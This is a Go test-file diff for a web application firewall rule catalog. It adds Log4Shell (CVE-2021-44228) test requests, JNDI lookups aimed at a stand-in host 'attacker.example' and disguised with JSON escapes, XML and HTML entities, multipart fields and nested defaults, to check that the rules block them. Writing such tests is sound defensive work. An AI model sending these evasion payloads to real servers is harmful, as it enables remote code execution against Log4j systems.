@@ -69,10 +69,24 @@ func verdict(t *testing.T, directives string, r request) (int, []int) {
 	return status, ids
 }
 
-// The catalog's exploit and benign requests, per CVE.
+// JSONEscape is the JSON escape of one UTF-16 code unit, built with an
+// explicit backslash so no tool or literal can decode it first.
+func JSONEscape(hex string) string { return string(rune(0x5c)) + "u" + hex }
+
+// multipart builds a multipart/form-data body with one part.
+func multipart(disposition, content string) string {
+	return strings.ReplaceAll("--XX\nContent-Disposition: form-data; "+disposition+"\nContent-Type: text/plain\n\n"+content+"\n--XX--\n", "\n", "\r\n")
+}
+
+var multipartType = map[string]string{"Content-Type": "multipart/form-data; boundary=XX"}
+
+// The catalog's exploit and benign requests, per CVE. blockedOnPurpose are
+// requests that are not exploits but that the rule refuses by design; the
+// scope text says so.
 var catalogCases = map[string]struct {
-	exploits []request
-	benign   []request
+	exploits         []request
+	benign           []request
+	blockedOnPurpose []request
 }{
 	"CVE-2021-44228": {
 		exploits: []request{
@@ -90,6 +104,49 @@ var catalogCases = map[string]struct {
 			{name: "json body", method: "POST", uri: "/api",
 				headers: map[string]string{"Content-Type": "application/json"},
 				body:    `{"name":"${jndi:ldap://attacker.example/a}"}`},
+			// Escapes the application's parser decodes before Log4j sees the string.
+			{name: "json escaped dollar", method: "POST", uri: "/api",
+				headers: map[string]string{"Content-Type": "application/json"},
+				body:    `{"name":"` + JSONEscape("0024") + `{jndi:ldap://attacker.example/a}"}`},
+			{name: "json escaped letter", method: "POST", uri: "/api",
+				headers: map[string]string{"Content-Type": "application/json"},
+				body:    `{"name":"${` + JSONEscape("006a") + `ndi:ldap://attacker.example/a}"}`},
+			{name: "json escaped brace and colon", method: "POST", uri: "/api",
+				headers: map[string]string{"Content-Type": "application/json"},
+				body:    `{"name":"$` + JSONEscape("007b") + `jndi` + JSONEscape("003a") + `ldap://attacker.example/a}"}`},
+			{name: "json escaped upper-case hex", method: "POST", uri: "/api",
+				headers: map[string]string{"Content-Type": "application/json"},
+				body:    `{"name":"${` + JSONEscape("004A") + `NDI:ldap://attacker.example/a}"}`},
+			{name: "json escaped entity", method: "POST", uri: "/api",
+				headers: map[string]string{"Content-Type": "application/json"},
+				body:    `{"name":"` + JSONEscape("0026") + `#36;{jndi:ldap://attacker.example/a}"}`},
+			{name: "xml decimal entity", method: "POST", uri: "/api",
+				headers: map[string]string{"Content-Type": "application/xml"},
+				body:    `<a>&#36;{jndi:ldap://attacker.example/a}</a>`},
+			{name: "xml hex entity", method: "POST", uri: "/api",
+				headers: map[string]string{"Content-Type": "text/xml"},
+				body:    `<a>&#x24;&#x7b;jndi:ldap://attacker.example/a}</a>`},
+			{name: "multipart filename", method: "POST", uri: "/upload", headers: multipartType,
+				body: multipart(`name="f"; filename="${jndi:ldap://attacker.example/a}"`, "hello")},
+			{name: "multipart file content", method: "POST", uri: "/upload", headers: multipartType,
+				body: multipart(`name="f"; filename="a.txt"`, "${jndi:ldap://attacker.example/a}")},
+			{name: "multipart field", method: "POST", uri: "/upload", headers: multipartType,
+				body: multipart(`name="user"`, "${jndi:ldap://attacker.example/a}")},
+			{name: "long key before a nested default", uri: "/",
+				headers: map[string]string{"X-A": "${" + strings.Repeat("a", 40) + ":-${jndi:ldap://attacker.example/a}}"}},
+			{name: "spaces in the lookup", uri: "/", headers: map[string]string{"X-A": "${ jndi : ldap://attacker.example/a}"}},
+			{name: "body without a content type", method: "POST", uri: "/api", body: "${jndi:ldap://attacker.example/a}"},
+			{name: "upper-case form content type", method: "POST", uri: "/login",
+				headers: map[string]string{"Content-Type": "Application/X-WWW-Form-Urlencoded"},
+				body:    "user=%24%7Bjndi:ldap://attacker.example/a%7D"},
+			{name: "html entities in a header", uri: "/", headers: map[string]string{"X-A": "&#36;&#123;jndi:ldap://attacker.example/a}"}},
+		},
+		blockedOnPurpose: []request{
+			// A lookup nested in another is how the obfuscated forms spell
+			// jndi, so any nested ${...${ is refused, as CRS 944150 does.
+			{name: "nested template in a header", uri: "/", headers: map[string]string{"X-Template": "${a${b}}"}},
+			{name: "nested shell default in a body", method: "POST", uri: "/run",
+				headers: map[string]string{"Content-Type": "text/plain"}, body: "echo ${PATH:-${HOME}/bin}"},
 		},
 		benign: []request{
 			{name: "plain get", uri: "/index.html?page=2"},
@@ -124,6 +181,11 @@ func TestCatalog_BlocksExploitPassesBenign(t *testing.T) {
 		for _, r := range c.benign {
 			if status, ids := verdict(t, directives, r); status != 0 || len(ids) != 0 {
 				t.Errorf("%s benign %q: status %d, rules %v, want it to pass", cve, r.name, status, ids)
+			}
+		}
+		for _, r := range c.blockedOnPurpose {
+			if status, _ := verdict(t, directives, r); status != 403 {
+				t.Errorf("%s %q is refused by design: status %d, want 403", cve, r.name, status)
 			}
 		}
 	}
